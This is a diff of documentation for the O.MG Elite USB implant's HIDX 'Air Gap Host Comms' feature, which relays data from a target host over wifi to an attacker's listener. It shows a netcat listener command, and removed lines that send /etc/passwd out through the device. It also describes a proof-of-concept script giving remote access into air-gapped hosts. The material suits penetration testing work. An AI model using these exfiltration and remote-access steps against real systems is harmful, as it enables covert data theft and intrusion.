@@ -46,9 +46,9 @@ After you have configured HIDX to your need, exfiltrating data is easy and strai
 
 
 ## HIDX - Air Gap Host Comms
-Using the USB control channel to accept data from the target host, the O.MG Elite device will relay the data over it's wifi radio to a connected "Catcher" server. This can be operated to send data from target, to target, or as a bi-directional data transfer pathway (ex: reverse shell).
+Using the USB control channel to accept data from the target host, the O.MG Elite device will relay the data over it's wifi radio to a connected "Catcher" server. This can be operated to send and receive data from/to the target host creating remote code execution.
 
-Right now as part of Early Access, Linux systems are supported as part of our reference implementations. Other operating systems coming later, however any operating system that supports raw HID access from the operating can be supported. 
+Right now as part of Early Access, Linux systems are supported as part of our reference implementations, while a Windows POC is being tested. Other operating systems might be coming later, however any operating system that supports raw HID access from the operating can be supported. 
 
 Please note due to limitations of the USB Specification, the maximum size of a packet sent over the Air Gap Comms system is 64 bytes at this time. Keep below that size to ensure you do not cause a reset on the USB Bus.
 
@@ -79,19 +79,9 @@ nc -kvl 0.0.0.0 1234
 
 More advanced connections can be possible utilizing custom tooling in the language of your choice and you can even design a custom (ascii) protocol for target and destination to communicate over. More advanced examples may be available in the [`tools/HIDX`](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX) folder of the GitHub Firmware Repository.
 
-### Directional Access ### 
+### Air Gap Host Comms in Action ### 
 
-The raw HID endpoint can be directional or unidirectional. Directional access can be used for payloads to exfiltrate data as part of your payload. As a simple proof of concept you can directly write to the socket using `echo` or `cat`.
-
-On the Target Host also known as the USB Host (Since the OMG Device is plugged in):
-```bash
-cat /etc/passwd > /dev/hidraw3
-```
-Will send the contents of `/etc/passwd` over the device to your configured destination.
-
-### Bidrectional Access ### 
-
-A proof of concept is provided in the [`tools/HIDX`](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX) folder which provides an example of how to connect Using the example code `hidhostpoc.py` you can create a reverse shell allowing full access into a host not connected to the same network as yourself. 
+A proof of concept is provided in the [`tools/HIDX`](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX) folder which provides an example of how to establish a bi-directional connection. Using the example code `hidhostpoc.py` you can create a bi-directional connection allowing full access into a host not connected to the same network as yourself. 
 
 To launch you need python3, no other dependencies are required at this time. Run the following command with the appropriate hid endpoint.  
 
